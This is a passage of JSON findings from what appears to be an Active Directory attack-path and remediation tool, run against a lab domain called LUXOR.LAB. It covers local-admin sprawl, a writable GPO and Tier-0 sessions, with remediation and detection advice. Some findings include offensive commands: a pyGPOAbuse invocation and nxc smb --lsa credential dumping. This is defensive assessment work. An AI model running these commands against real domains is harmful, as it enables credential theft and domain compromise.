"IT-SUPPORT@LUXOR.LAB → WS-0149.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0150.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0151.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0152.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0153.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0154.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0155.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0156.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0157.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0158.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0159.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0160.LUXOR.LAB", "detail": "AdminTo"}], "commands": ["# confirm on a sample host (defender check):", "Get-LocalGroupMember -Group Administrators"], "references": ["https://learn.microsoft.com/windows-server/identity/laps/laps-overview"], "id": "c2810d0583bb", "ease": 0.9, "score": 68, "mitre": [{"id": "T1550.002", "name": "Use Alternate Authentication Material: Pass the Hash"}], "remediation": ["Deploy Windows LAPS so every machine has a unique, rotated local administrator password.", "Remove standing local-admin rights; use just-in-time elevation.", "Restrict or disable NTLM where possible and enable Credential Guard."], "detection": ["Event 4624 Logon Type 3 using NTLM from an unexpected source.", "One account authenticating to many hosts within minutes (lateral-movement fan-out)."], "rel_ids": ["AdminTo:IT-SUPPORT->WS-0001.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0002.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0003.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0004.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0005.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0006.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0007.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0008.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0009.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0010.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0011.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0012.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0013.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0014.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0015.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0016.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0017.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0018.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0019.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0020.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0021.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0022.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0023.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0024.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0025.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0026.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0027.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0028.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0029.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0030.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0031.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0032.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0033.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0034.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0035.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0036.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0037.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0038.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0039.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0040.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0041.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0042.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0043.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0044.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0045.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0046.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0047.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0048.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0049.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0050.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0051.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0052.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0053.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0054.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0055.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0056.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0057.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0058.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0059.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0060.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0061.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0062.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0063.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0064.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0065.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0066.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0067.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0068.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0069.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0070.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0071.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0072.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0073.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0074.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0075.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0076.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0077.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0078.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0079.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0080.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0081.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0082.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0083.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0084.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0085.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0086.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0087.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0088.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0089.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0090.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0091.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0092.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0093.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0094.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0095.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0096.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0097.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0098.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0099.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0100.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0101.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0102.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0103.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0104.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0105.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0106.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0107.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0108.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0109.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0110.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0111.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0112.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0113.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0114.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0115.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0116.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0117.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0118.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0119.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0120.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0121.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0122.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0123.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0124.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0125.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0126.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0127.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0128.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0129.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0130.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0131.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0132.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0133.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0134.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0135.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0136.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0137.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0138.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0139.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0140.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0141.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0142.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0143.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0144.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0145.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0146.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0147.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0148.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0149.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0150.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0151.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0152.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0153.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0154.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0155.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0156.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0157.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0158.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0159.LUXOR.LAB", "AdminTo:IT-SUPPORT->WS-0160.LUXOR.LAB"], "impact": {"users_cut_off": 37, "users_through": 46, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 160}, "why_critical": "Fixing this alone cuts 37 of 64 exposed users off from Tier-0.", "effort": "High", "effort_reason": "160 separate changes (for example, one per host); plan a rollout.", "effort_rule": "effort.many_changes", "fix_options": [{"fix": "Remove IT-SUPPORT from the local Administrators group on WS-0001.LUXOR.LAB (use Windows LAPS for local admin).", "effect": "IT-SUPPORT's 38 members (AMIRA.AZIZ, AMIRA.ELSAYED, AMIRA.WAHBA, DALIA.AZIZ +34 more) lose only this right: local admin on WS-0001.LUXOR.LAB.", "effort": "Low", "effort_reason": "Remove one permission IT-SUPPORT holds on WS-0001.LUXOR.LAB; nothing else depends on it.", "users_cut_off": null, "id": "AdminTo:IT-SUPPORT->WS-0001.LUXOR.LAB", "kept": false}, {"fix": "Remove IT-SUPPORT from the local Administrators group on WS-0002.LUXOR.LAB (use Windows LAPS for local admin).", "effect": "IT-SUPPORT's 38 members (AMIRA.AZIZ, AMIRA.ELSAYED, AMIRA.WAHBA, DALIA.AZIZ +34 more) lose only this right: local admin on WS-0002.LUXOR.LAB.", "effort": "Low", "effort_reason": "Remove one permission IT-SUPPORT holds on WS-0002.LUXOR.LAB; nothing else depends on it.", "users_cut_off": null, "id": "AdminTo:IT-SUPPORT->WS-0002.LUXOR.LAB", "kept": false}, {"fix": "Remove IT-SUPPORT from the local Administrators group on WS-0003.LUXOR.LAB (use Windows LAPS for local admin).", "effect": "IT-SUPPORT's 38 members (AMIRA.AZIZ, AMIRA.ELSAYED, AMIRA.WAHBA, DALIA.AZIZ +34 more) lose only this right: local admin on WS-0003.LUXOR.LAB.", "effort": "Low", "effort_reason": "Remove one permission IT-SUPPORT holds on WS-0003.LUXOR.LAB; nothing else depends on it.", "users_cut_off": null, "id": "AdminTo:IT-SUPPORT->WS-0003.LUXOR.LAB", "kept": false}, {"fix": "Remove IT-SUPPORT from the local Administrators group on WS-0004.LUXOR.LAB (use Windows LAPS for local admin).", "effect": "IT-SUPPORT's 38 members (AMIRA.AZIZ, AMIRA.ELSAYED, AMIRA.WAHBA, DALIA.AZIZ +34 more) lose only this right: local admin on WS-0004.LUXOR.LAB.", "effort": "Low", "effort_reason": "Remove one permission IT-SUPPORT holds on WS-0004.LUXOR.LAB; nothing else depends on it.", "users_cut_off": null, "id": "AdminTo:IT-SUPPORT->WS-0004.LUXOR.LAB", "kept": false}, {"fix": "Remove IT-SUPPORT from the local Administrators group on WS-0005.LUXOR.LAB (use Windows LAPS for local admin).", "effect": "IT-SUPPORT's 38 members (AMIRA.AZIZ, AMIRA.ELSAYED, AMIRA.WAHBA, DALIA.AZIZ +34 more) lose only this right: local admin on WS-0005.LUXOR.LAB.", "effort": "Low", "effort_reason": "Remove one permission IT-SUPPORT holds on WS-0005.LUXOR.LAB; nothing else depends on it.", "users_cut_off": null, "id": "AdminTo:IT-SUPPORT->WS-0005.LUXOR.LAB", "kept": false}, {"fix": "…and 155 more of the same kind.", "effort": "High", "effort_reason": "", "id": null}], "keep_alternative": {"keep": "IT-SUPPORT@LUXOR.LAB->WS-0001.LUXOR.LAB", "changes": [{"fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"}, {"fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "effort": "Low", "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"}, {"fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "effort": "High", "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"}, {"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effort": "Medium", "id": "DCSync:SVC-BACKUP->LUXOR.LAB"}, {"fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"}]}, "source": [{"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0001.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0002.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0003.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0004.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0005.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0006.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0007.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0008.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0009.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0010.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0011.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0012.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0013.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0014.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0015.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0016.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0017.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0018.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0019.LUXOR.LAB"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0020.LUXOR.LAB"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "GPO_ABUSE", "rule_id": "GPO_ABUSE.genericwrite", "title": "Writable GPO: GPO-EDITORS@LUXOR.LAB → DC SECURITY BASELINE@LUXOR.LAB", "affected": "GPO-EDITORS@LUXOR.LAB → DC SECURITY BASELINE@LUXOR.LAB", "severity": "HIGH", "description": "GPO-EDITORS@LUXOR.LAB can modify GPO 'DC SECURITY BASELINE@LUXOR.LAB'. Editing the GPO pushes attacker-controlled policy (scheduled task, immediate task, local-admin membership) to every linked computer or user.", "evidence": [{"source": "acl", "object": "GPO-EDITORS@LUXOR.LAB → DC SECURITY BASELINE@LUXOR.LAB", "detail": "genericwrite", "file": "20261201090000_gpos.json"}], "commands": ["# enumerate links, then abuse with pyGPOAbuse / SharpGPOAbuse", "pygpoabuse.py LUXOR.LAB/USER:PASS -gpo-id '<GUID>' -command 'whoami'"], "references": ["https://attack.mitre.org/techniques/T1484/001/"], "id": "912cb5a1132f", "confidence": "HIGH", "confidence_reason": "write ACE on a Group Policy object", "ease": 0.85, "score": 64, "mitre": [{"id": "T1484.001", "name": "Domain or Tenant Policy Modification: Group Policy Modification"}], "remediation": ["Restrict GPO edit/owner rights to Tier-0 administrators.", "Review delegated permissions on every GPO linked to servers, DCs or admin workstations.", "Version-control and alert on GPO changes."], "detection": ["Event 5136 on groupPolicyContainer objects (gPCFileSysPath, versionNumber).", "Event 5145 / file auditing for writes under SYSVOL\\Policies (e.g. ScheduledTasks.xml)."], "rel_ids": ["ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"], "impact": {"users_cut_off": 4, "users_through": 50, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "Fixing this alone cuts 4 of 64 exposed users off from Tier-0.", "effort": "Medium", "effort_reason": "Removes GPO edit rights from a group; confirm who manages this GPO first.", "effort_rule": "effort.gpo_rights", "fix_options": [{"fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "effect": "GPO-EDITORS's 4 members (JANA.LABIB, RAMI.TAWFIK, SVC-REPORTS, ZEYAD.BADAWI) lose only this right: GenericWrite over DC SECURITY BASELINE.", "effort": "Low", "effort_reason": "Remove one permission GPO-EDITORS holds on DC SECURITY BASELINE; nothing else depends on it.", "users_cut_off": 4, "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE", "kept": false}], "keep_alternative": {"keep": "GPO-EDITORS@LUXOR.LAB->DC SECURITY BASELINE@LUXOR.LAB", "changes": [{"fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"}, {"fix": "Remove JANA.LABIB from GPO-EDITORS.", "effort": "Medium", "id": "MemberOf:JANA.LABIB->GPO-EDITORS"}, {"fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "effort": "High", "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"}, {"fix": "Remove RAMI.TAWFIK from GPO-EDITORS.", "effort": "Medium", "id": "MemberOf:RAMI.TAWFIK->GPO-EDITORS"}, {"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effort": "Medium", "id": "DCSync:SVC-BACKUP->LUXOR.LAB"}, {"fix": "Remove SVC-REPORTS from GPO-EDITORS.", "effort": "Medium", "id": "MemberOf:SVC-REPORTS->GPO-EDITORS"}, {"fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"}, {"fix": "Remove ZEYAD.BADAWI from GPO-EDITORS.", "effort": "Medium", "id": "MemberOf:ZEYAD.BADAWI->GPO-EDITORS"}]}, "source": [{"collector": "acl", "file": "20261201090000_gpos.json", "object": "GPO-EDITORS@LUXOR.LAB → DC SECURITY BASELINE@LUXOR.LAB"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "PRIVILEGED_SESSION", "title": "Privileged session: ADM-KARIM@LUXOR.LAB on APP01.LUXOR.LAB", "affected": "ADM-KARIM@LUXOR.LAB@APP01.LUXOR.LAB", "severity": "HIGH", "description": "Tier-0 principal ADM-KARIM@LUXOR.LAB has a session on APP01.LUXOR.LAB. Local admin on APP01.LUXOR.LAB means that credential can be dumped from memory and reused.", "evidence": [{"source": "bloodhound", "object": "ADM-KARIM@LUXOR.LAB@APP01.LUXOR.LAB", "detail": "HasSession"}], "commands": ["# with local admin on APP01.LUXOR.LAB, dump LSASS and extract ADM-KARIM@LUXOR.LAB's secret", "nxc smb APP01.LUXOR.LAB -u USER -p PASS --lsa"], "references": ["https://attack.mitre.org/techniques/T1003/001/"], "id": "9b2eb9615803", "confidence": "MEDIUM", "confidence_reason": "session data is point-in-time and may be stale", "rule_id": "PRIVILEGED_SESSION", "ease": 0.8, "score": 60, "mitre": [{"id": "T1003.001", "name": "OS Credential Dumping: LSASS Memory"}, {"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Enforce a tiered admin model: Tier-0 accounts only log on to Tier-0 systems (use Privileged Access Workstations).", "Add administrators to Protected Users and enable LSA protection (RunAsPPL) and Credential Guard.", "Log off stale admin sessions on member servers and workstations."], "detection": ["Event 4624 logons by Tier-0 accounts on non-Tier-0 hosts.", "Process access to lsass.exe (Sysmon Event 10) on hosts where admins are logged on."], "rel_ids": ["HasSession:APP01.LUXOR.LAB->ADM-KARIM"], "impact": {"users_cut_off": 0, "users_through": 46, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "On routes to Tier-0 for 46 users; each has another route, so fixing it alone cuts no one off. Combine it with the exposure plan.", "effort": "Medium", "effort_reason": "Changes how ADM-KARIM works: sign out of APP01.LUXOR.LAB, and enforce tiering with a deny-logon policy.", "effort_rule": "effort.session", "fix_options": [{"fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effect": "No permission is removed: ADM-KARIM stops signing in to APP01.LUXOR.LAB.", "effort": "Medium", "effort_reason": "Changes how ADM-KARIM works: sign out of APP01.LUXOR.LAB, and enforce tiering with a deny-logon policy.", "users_cut_off": 9, "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM", "kept": false}], "keep_alternative": {"keep": "APP01.LUXOR.LAB->ADM-KARIM@LUXOR.LAB", "changes": [{"fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "effort": "Low", "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"}, {"fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "effort": "High", "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"}, {"fix": "Remove the GenericAll permission SERVER-OPS holds on APPLICATIONS.", "effort": "Low", "id": "ACL:genericall:SERVER-OPS->APPLICATIONS"}, {"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effort": "Medium", "id": "DCSync:SVC-BACKUP->LUXOR.LAB"}, {"fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"}]}, "source": [{"collector": "bloodhound", "object": "ADM-KARIM@LUXOR.LAB@APP01.LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1101"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "PRIVILEGED_SESSION", "title": "Privileged session: ADM-NOUR@LUXOR.LAB on WS-0042.LUXOR.LAB", "affected": "ADM-NOUR@LUXOR.LAB@WS-0042.LUXOR.LAB", "severity": "HIGH", "description": "Tier-0 principal ADM-NOUR@LUXOR.LAB has a session on WS-0042.LUXOR.LAB. Local admin on WS-0042.LUXOR.LAB means that credential can be dumped from memory and reused. Non-Tier-0 principals with local admin there: IT-SUPPORT@LUXOR.LAB.", "evidence": [{"source": "bloodhound", "object": "ADM-NOUR@LUXOR.LAB@WS-0042.LUXOR.LAB", "detail": "HasSession"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0042.LUXOR.LAB", "detail": "AdminTo"}], "commands": ["# with local admin on WS-0042.LUXOR.LAB, dump LSASS and extract ADM-NOUR@LUXOR.LAB's secret", "nxc smb WS-0042.LUXOR.LAB -u USER -p PASS --lsa"], "references": ["https://attack.mitre.org/techniques/T1003/001/"], "id": "972b378944d7", "confidence": "MEDIUM", "confidence_reason": "session data is point-in-time and may be stale", "rule_id": "PRIVILEGED_SESSION", "ease": 0.8, "score": 60, "mitre": [{"id": "T1003.001", "name": "OS Credential Dumping: LSASS Memory"}, {"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Enforce a tiered admin model: Tier-0 accounts only log on to Tier-0 systems (use Privileged Access Workstations).", "Add administrators to Protected Users and enable LSA protection (RunAsPPL) and Credential Guard.", "Log off stale admin sessions on member servers and workstations."], "detection": ["Event 4624 logons by Tier-0 accounts on non-Tier-0 hosts.", "Process access to lsass.exe (Sysmon Event 10) on hosts where admins are logged on."], "rel_ids": ["HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"], "impact": {"users_cut_off": 0, "users_through": 46, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "On routes to Tier-0 for 46 users; each has another route, so fixing it alone cuts no one off. Combine it with the exposure plan.", "effort": "Medium", "effort_reason": "Changes how ADM-NOUR works: sign out of WS-0042.LUXOR.LAB, and enforce tiering with a deny-logon policy.", "effort_rule": "effort.session", "fix_options": [{"fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effect": "No permission is removed: ADM-NOUR stops signing in to WS-0042.LUXOR.LAB.", "effort": "Medium", "effort_reason": "Changes how ADM-NOUR works: sign out of WS-0042.LUXOR.LAB, and enforce tiering with a deny-logon policy.", "users_cut_off": 37, "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR", "kept": false}], "keep_alternative": {"keep": "WS-0042.LUXOR.LAB->ADM-NOUR@LUXOR.LAB", "changes": [{"fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"}, {"fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "effort": "Low", "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"}, {"fix": "Remove IT-SUPPORT from the local Administrators group on WS-0042.LUXOR.LAB (use Windows LAPS for local admin).", "effort": "Low", "id": 